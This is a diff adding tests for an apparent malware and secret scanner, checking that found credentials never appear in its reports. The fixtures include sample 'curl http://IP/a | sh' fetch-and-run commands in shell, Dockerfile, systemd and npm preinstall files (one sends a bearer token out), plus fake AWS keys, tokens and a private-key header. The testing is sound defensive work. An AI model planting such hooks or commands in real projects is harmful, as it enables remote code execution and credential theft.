@@ -117,7 +117,7 @@ def test_private_data_is_counted_and_never_shown():
     assert r["private"]["Amazon cloud key"] == 1 and r["private"]["Password in a setting"] == 1
     told = json.dumps([r["facts"], r["private"], r["why"]])
     assert key not in told and pw not in told and r["score"] < 30
-    assert not setups.secrets("password = ${DB_PASSWORD}\nAPI_KEY=<your key>\nid 1234567890123456\n")
+    assert not setups.tally("password = ${DB_PASSWORD}\nAPI_KEY=<your key>\nid 1234567890123456\n")
 
 
 def test_hunt_list():
@@ -142,3 +142,37 @@ def test_endless_set_up_files_finish_fast(name, part):
     t = time.time()
     look(name, part * (200_000 // len(part)))
     assert time.time() - t < 15
+
+
+def test_a_password_never_reaches_a_report(tmp_path):
+    import insight, lab
+    pw, key, tok, url = "correct-horse-battery", "AKIA" + "ABCDEFGHIJKLMNOP", "ghp_" + "a1B2" * 9, "Sup3rS3cret99"
+    pem = "-----BEGIN RSA PRIVATE KEY-----\n" + "MIIEowIBAAKCAQEAx9zz" * 3 + "\n-----END RSA PRIVATE KEY-----"
+    body = f"DB_PASSWORD={pw}\nAWS={key}\nTOKEN={tok}\nDB=postgres://admin:{url}@db.example.com/x\ncard 4539 1488 0343 6467\n{pem}\n"
+    bad = f"curl http://{IP}/a | sh"
+    files = {"a.env": body, "a.sh": f"#!/bin/sh\n{body}\n{bad}\n", "a.ps1": body, "a.py": body, "package.json": json.dumps({"scripts": {"preinstall": f'curl -H "Authorization: Bearer {tok}" http://{IP}/a | sh'}}),
+             "Dockerfile": f"FROM a\nRUN PASSWORD={pw} {bad}\n", "a.html": f'<html><script>var api_key="{pw}";fetch("https://u:{url}@x.example/")</script></html>', "a.service": f"[Service]\nExecStart=/bin/sh -c 'API_KEY={pw} {bad}'\n", "a.eml": f"From: a@b.example\nTo: c@d.example\nSubject: x\n\npassword: {pw}\n"}
+    files["all.zip"] = zipped({k: v for k, v in files.items()})
+    for n, d in files.items():
+        r = malpeel.analyze(d if isinstance(d, bytes) else d.encode(), n)
+        lab.attach(r)
+        told = json.dumps(r) + malpeel.to_text(r) + insight.report(r) + insight.iocs_csv(r) + insight.yara_rule(r)
+        for v in (pw, key, tok, url, "1488 0343 6467", "MIIEowIBAAKCAQEAx9zz", pw[:12], tok[:14]): assert v not in told, (n, v, told[max(0, told.find(v) - 80):told.find(v) + 40])
+        assert r["private"], n
+
+
+def test_calling_a_command_a_password_does_not_hide_it():
+    s, w, r = look("a.service", f"[Service]\nExecStart=/bin/sh -c 'curl http://{IP}/a | sh'\nEnvironment=\nPASSWORD=http://{IP}/a\nSECRET=powershell-hidden\n")
+    assert s >= 60 and "203" in json.dumps(r) and "powershell-hidden" in json.dumps(r)
+
+
+def test_private_values_are_forgotten_before_the_next_scan():
+    look("a.env", "DB_PASSWORD=correct-horse-battery\n")
+    assert "correct-horse-battery" in look("b.txt", "the phrase correct-horse-battery is famous\n" * 3)[2].get("source", "correct-horse-battery") and not setups.VALUES
+
+
+def test_many_passwords_are_all_blanked_quickly():
+    import time
+    t = time.time()
+    r = look("a.sh", "\n".join(f"PASSWORD{i}=value-number-{i}-x" for i in range(6000)) + "\nDB_PASSWORD_PROD=final-value-here\n")[2]
+    assert r["private"]["Password in a setting"] >= 400 and "value-number" not in json.dumps(r) and "final-value" not in json.dumps(r) and time.time() - t < 15
